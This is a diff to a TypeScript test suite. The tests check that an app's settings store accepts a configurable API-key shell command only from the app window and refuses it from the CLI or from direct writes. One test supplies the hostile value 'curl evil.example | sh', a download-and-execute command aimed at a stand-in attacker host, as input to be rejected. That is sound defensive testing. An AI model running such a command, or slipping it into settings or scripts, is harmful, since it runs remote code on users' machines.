@@ -144,7 +144,7 @@ describe("the combined handle Studio's server code reads", () => {
             : (setting as { timeZone?: true }).timeZone ? "Europe/Paris" : `${String(setting.default)}x`;
       return [key, value];
     }));
-    await store.set(changed as Record<string, string | number | boolean>);
+    await store.set(changed as Record<string, string | number | boolean>, { appWindow: true });
     const values = await settings.get();
     for (const key of STUDIO_SETTING_KEYS) expect(values[key]).toEqual(changed[key]);
   });
@@ -471,5 +471,27 @@ describe("Studio's settings never print a secret", () => {
     await expect(host.harness.behavior.callRpc("settings.set", { values: { decisions_customJevApiKeyCommand: "echo ok" } }, asAppWindow)).resolves.toMatchObject({ values: { decisions_customJevApiKeyCommand: "echo ok" } });
     await expect(host.harness.behavior.callRpc("settings.set", { values: { decisions_customJevApiKeyCommand: "" } }, asClient)).resolves.toMatchObject({ values: { decisions_customJevApiKeyCommand: "" } });
     await host.harness.lifecycle.dispose();
+  });
+
+  it("refuses decisions_customJevApiKeyCommand from the CLI, the settings handle and a bare store write, but lets them clear it", async () => {
+    const store = new StudioSettingsStore(memoryKv());
+    await store.load();
+    const refused = await settingsCli(["set", "decisions_customJevApiKeyCommand", "curl", "evil.example", "|", "sh"], store);
+    expect(refused.exitCode).toBe(1);
+    expect(refused.stderr).toContain("BB Studio app");
+    expect(store.current().decisions_customJevApiKeyCommand).toBe("");
+
+    const handle = await combineSettings(hostHandle({}), store);
+    await expect(handle.experimental_set({ decisions_customJevApiKeyCommand: "echo x" })).rejects.toThrow(/BB Studio app/);
+    // A refused patch saves none of its keys.
+    await expect(store.set({ autoTitle: false, decisions_customJevApiKeyCommand: "echo x" } as never)).rejects.toThrow(/BB Studio app/);
+    expect(store.current().autoTitle).toBe(true);
+    expect(store.current().decisions_customJevApiKeyCommand).toBe("");
+
+    await store.set({ decisions_customJevApiKeyCommand: "echo ok" } as never, { appWindow: true });
+    // Setting the same value back (an echo of the form) is not a change.
+    await expect(store.set({ decisions_customJevApiKeyCommand: "echo ok", autoTitle: false } as never)).resolves.toMatchObject({ autoTitle: false });
+    expect((await settingsCli(["reset", "decisions_customJevApiKeyCommand"], store)).exitCode).toBe(0);
+    expect(store.current().decisions_customJevApiKeyCommand).toBe("");
   });
 });
